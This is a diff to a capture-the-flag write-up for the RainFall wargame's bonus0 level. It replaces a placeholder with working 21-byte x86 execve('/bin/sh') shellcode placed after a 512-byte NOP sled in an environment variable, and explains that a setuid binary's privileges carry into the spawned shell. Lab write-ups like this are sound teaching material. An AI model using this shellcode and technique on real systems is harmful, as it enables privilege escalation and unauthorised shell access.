@@ -77,8 +77,11 @@ executable (`readelf -l` shows `GNU_STACK ... RWE`) and ASLR is off (`randomize_
 so the classic move works: stash shellcode in an env var and return into it.
 
 ```bash
-bonus0@RainFall:~$ export EGG=$(python -c 'print "\x90"*512 + "<execve /bin/sh>"')
+bonus0@RainFall:~$ export EGG=$(python -c 'print "\x90"*512 + "\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\xcd\x80"')
 ```
+
+That tail is a no-null 21-byte `execve("/bin/sh")` (the same one level9 uses); the setuid euid
+rides straight through `execve`, so nothing fancier is needed.
 
 A 512-byte NOP sled up front means I only have to land somewhere in `EGG`, not on an exact byte.
 Find roughly where it sits (ASLR off, so it's stable) with a tiny `getenv` helper
